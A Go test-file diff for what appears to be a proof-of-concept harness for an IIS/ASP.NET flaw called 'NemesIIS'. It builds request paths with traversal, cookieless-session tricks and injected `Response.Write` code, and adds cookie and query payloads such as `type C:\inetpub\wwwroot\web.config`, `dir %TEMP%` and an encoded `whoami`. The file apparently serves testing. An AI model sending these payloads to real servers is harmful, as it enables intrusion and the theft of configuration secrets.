@@ -2,6 +2,7 @@ package core
 
 import (
 	"encoding/json"
+	"maps"
 	"net/http/httptest"
 	"net/url"
 	"slices"
@@ -29,6 +30,7 @@ func TestNemesIISPoC(t *testing.T) {
 	}
 	s.P.plugins, s.enabled = append(s.P.plugins, pl), append(s.enabled, pl)
 	q := func(v string) string { return "\u201c" + v + "\u201d" }
+	cookie := "lb=x9"
 	get := func(query, form string, code ...string) *httptest.ResponseRecorder {
 		segs := strings.Split("/(S(ab12cd34ef56gh78))/x\u201c\u2028"+strings.Join(code, "\u2028")+"\u2028'"+strings.Repeat("/...", 8)+
 			"/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx", "/")
@@ -39,7 +41,7 @@ func TestNemesIISPoC(t *testing.T) {
 		if form != "" {
 			req = httptest.NewRequest("POST", strings.Join(segs, "/")+"?"+query, strings.NewReader(form))
 			req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
-			req.Header.Set("Cookie", "lb=x9")
+			req.Header.Set("Cookie", cookie)
 		}
 		req.Header.Set("User-Agent", "nemesiis-cve-2026-142748-poc")
 		rec := httptest.NewRecorder()
@@ -122,5 +124,24 @@ func TestNemesIISPoC(t *testing.T) {
 	}
 	if fetched > 0 {
 		t.Errorf("%d internal fetches", fetched)
+	}
+	// a cookie with a backslash or quotes is kept as sent, as ASP.NET keeps it; the server
+	// variables give the site's folder and the Host header
+	cookie = `c=type C:\inetpub\wwwroot\web.config; lb="q"`
+	rec := get("x=1", "y=2", "Response.Write(Request.Cookies("+q("c")+").Value)", "Response.Write(Request.Cookies("+q("LB")+").Value)",
+		"Response.Write(Request.ServerVariables("+q("HTTP_HOST")+"))", "Response.Write(Request.ServerVariables("+q("SERVER_SOFTWARE")+"))")
+	if want := `type C:\inetpub\wwwroot\web.config"q"example.comMicrosoft-IIS/10.0`; rec.Code != 200 || rec.Body.String() != want {
+		t.Errorf("cookies and server variables: %d %q, want %q", rec.Code, rec.Body.String(), want)
+	}
+}
+
+// Query and form values are decoded as ASP.NET decodes them: a valid %XX or %uXXXX escape is
+// decoded and one that is not stays as sent, so a Windows variable survives.
+func TestAddParamsASPNET(t *testing.T) {
+	got := map[string]string{}
+	addParams(got, "c=dir%20%TEMP%&U=%u0077hoami&x=a+b%2&y=%zz%41&c=second")
+	want := map[string]string{"c": "dir %TEMP%", "u": "whoami", "x": "a b%2", "y": "%zzA"}
+	if !maps.Equal(got, want) {
+		t.Errorf("%q, want %q", got, want)
 	}
 }
